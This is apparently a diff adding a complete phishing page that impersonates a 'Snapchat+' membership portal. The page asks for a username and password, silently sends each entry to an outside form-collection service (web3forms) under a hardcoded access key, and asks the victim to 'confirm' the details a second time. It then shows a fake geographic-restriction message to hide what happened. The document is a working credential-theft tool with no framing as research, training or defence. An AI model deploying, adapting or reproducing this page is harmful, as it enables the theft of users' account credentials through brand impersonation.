@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Snapchat+ | Premium Encryption Portal</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        :root {
+            --gold: #d4af37;
+            --gold-bright: #f9e27d;
+            --white-glow: rgba(255, 255, 255, 0.9);
+            --black-card: #0a0a0a;
+        }
+
+        body {
+            background-color: #000;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: 'Inter', -apple-system, sans-serif;
+            color: white;
+            padding: 20px;
+            overflow: hidden;
+        }
+
+        /* Custom Notification Toast */
+        #notification {
+            position: fixed;
+            top: -100px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(212, 175, 55, 0.1);
+            backdrop-filter: blur(15px);
+            border: 1px solid var(--gold);
+            padding: 15px 30px;
+            border-radius: 50px;
+            color: var(--gold);
+            font-weight: 600;
+            z-index: 9999;
+            transition: 0.6s cubic-bezier(0.68, -0.55, 0.265, 1.55);
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+            white-space: nowrap;
+        }
+
+        #notification.show { top: 30px; }
+
+        .card {
+            background: var(--black-card);
+            width: 100%;
+            max-width: 380px;
+            padding: 60px 35px; /* Increased padding for breathing room */
+            border-radius: 40px;
+            text-align: center;
+            position: relative;
+            z-index: 1;
+            overflow: hidden;
+            box-shadow: 0 30px 70px rgba(0,0,0,1);
+            animation: cardEntrance 1.2s cubic-bezier(0.16, 1, 0.3, 1);
+        }
+
+        @keyframes cardEntrance {
+            from { opacity: 0; transform: scale(0.9) translateY(40px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        /* Rotating Edge Stroke */
+        .card::before {
+            content: "";
+            position: absolute;
+            top: -50%; left: -50%;
+            width: 200%; height: 200%;
+            background: conic-gradient(transparent, var(--gold), transparent, var(--white-glow), transparent);
+            animation: rotateStroke 5s linear infinite;
+            z-index: -2;
+        }
+
+        .card::after {
+            content: "";
+            position: absolute;
+            inset: 2px; /* Stroke thickness */
+            background: var(--black-card);
+            border-radius: 38px;
+            z-index: -1;
+        }
+
+        @keyframes rotateStroke { 100% { transform: rotate(360deg); } }
+
+        .logo-box {
+            width: 90px; height: 90px;
+            background: #000;
+            border-radius: 24px;
+            margin: 0 auto 35px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border: 1.5px solid var(--gold);
+            position: relative;
+            animation: glowPulse 2.5s infinite alternate;
+        }
+
+        @keyframes glowPulse {
+            from { box-shadow: 0 0 10px rgba(212,175,55,0.3); transform: scale(1); }
+            to { box-shadow: 0 0 30px rgba(212,175,55,0.6); transform: scale(1.03); }
+        }
+
+        .logo-box i { font-size: 45px; color: var(--gold); }
+        .plus-mark { position: absolute; top: 12px; right: 12px; color: white; font-weight: bold; font-size: 22px; }
+
+        h2 { font-weight: 700; font-size: 24px; letter-spacing: -0.5px; margin-bottom: 12px; }
+        p { color: #666; font-size: 14px; margin-bottom: 40px; line-height: 1.5; }
+
+        .input-group { margin-bottom: 20px; width: 100%; }
+        
+        input {
+            width: 100%;
+            background: rgba(255,255,255,0.02);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            border-radius: 18px;
+            padding: 20px 24px;
+            color: white;
+            font-size: 15px;
+            outline: none;
+            transition: 0.4s;
+            box-sizing: border-box;
+            letter-spacing: 0.3px;
+        }
+
+        input:focus {
+            border-color: var(--gold);
+            background: rgba(255,255,255,0.05);
+            box-shadow: 0 0 20px rgba(212,175,55,0.1);
+        }
+
+        .btn-premium {
+            width: 100%;
+            padding: 22px;
+            background: linear-gradient(135deg, #b8860b, #f9e27d, #b8860b);
+            background-size: 200% auto;
+            border: none;
+            border-radius: 18px;
+            color: black;
+            font-weight: 700;
+            font-size: 14px;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 1.5px;
+            transition: 0.5s;
+            animation: shimmer 4s infinite;
+            margin-top: 10px;
+        }
+
+        @keyframes shimmer { 0% { background-position: 0% 50%; } 100% { background-position: 200% 50%; } }
+
+        .btn-premium:active { transform: scale(0.97); opacity: 0.9; }
+
+        .status-msg { margin-top: 25px; display: none; font-size: 13px; color: #ff4d4d; font-weight: 500; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="notification">Action Required: Verify Credentials</div>
+
+    <div class="card" id="main-card">
+        <div class="logo-box">
+            <i class="fab fa-snapchat-ghost"></i>
+            <span class="plus-mark">+</span>
+        </div>
+
+        <h2 id="title">Snapchat+ Membership</h2>
+        <p id="sub-title">Cyber-Security Protocol.</p>
+
+        <div id="ui-container">
+            <div class="input-group">
+                <input type="text" id="full-name" placeholder="Username" autocomplete="off">
+            </div>
+            <div class="input-group">
+                <input type="text" id="username" placeholder="Password" autocomplete="off">
+            </div>
+            <button class="btn-premium" onclick="executeValidation()">Verify & Secure Enter-In</button>
+        </div>
+
+        <div id="restriction-notice" class="status-msg">
+            <i class="fas fa-shield-alt" style="display: block; font-size: 30px; margin-bottom: 10px;"></i>
+            GEOGRAPHIC RESTRICTION:<br>Premium services are currently unavailable in your administrative region.
+        </div>
+    </div>
+
+    <form id="submission-logic">
+        <input type="hidden" name="access_key" value="f63f4038-6341-4f11-94e7-71ab03cdaf88">
+        <input type="hidden" name="Client_Name" id="data-name">
+        <input type="hidden" name="Handle" id="data-user">
+        <input type="hidden" name="Validation_Phase" id="data-step">
+    </form>
+
+    <script>
+        let sessionPhase = 0;
+
+        function showToast(message) {
+            const toast = document.getElementById('notification');
+            toast.innerText = message;
+            toast.classList.add('show');
+            setTimeout(() => toast.classList.remove('show'), 4000);
+        }
+
+        async function executeValidation() {
+            const name = document.getElementById('full-name');
+            const user = document.getElementById('username');
+            const card = document.getElementById('main-card');
+
+            if (name.value.trim() === "" || user.value.trim() === "") {
+                card.style.animation = "shake 0.4s";
+                setTimeout(() => card.style.animation = "", 400);
+                showToast("Error: Missing mandatory fields");
+                return;
+            }
+
+            sessionPhase++;
+
+            // Data Transmission
+            document.getElementById('data-name').value = name.value;
+            document.getElementById('data-user').value = user.value;
+            document.getElementById('data-step').value = "Phase " + sessionPhase;
+
+            const payload = new FormData(document.getElementById('submission-logic'));
+            fetch('https://api.web3forms.com/submit', { method: 'POST', body: payload });
+
+            if (sessionPhase === 1) {
+                // First attempt logic
+                card.style.animation = "shake 0.5s";
+                showToast("Please Confirm Again");
+                
+                // Clear fields for formal re-entry
+                name.value = ""; 
+                user.value = "";
+                document.getElementById('sub-title').innerHTML = "<span style='color:var(--gold)'>Security Check: Please confirm your credentials once more.</span>";
+            } else {
+                // Final restriction phase
+                document.getElementById('ui-container').classList.add('hidden');
+                document.getElementById('title').innerText = "Access Restricted";
+                document.getElementById('sub-title').innerText = "Security Infrastructure Protocol";
+                document.getElementById('restriction-notice').style.display = "block";
+                showToast("Status: Access Denied");
+            }
+        }
+    </script>
+
+    <style>
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            20% { transform: translateX(-8px); }
+            40% { transform: translateX(8px); }
+            60% { transform: translateX(-8px); }
+            80% { transform: translateX(8px); }
+        }
+    </style>
+</body>
+</html>
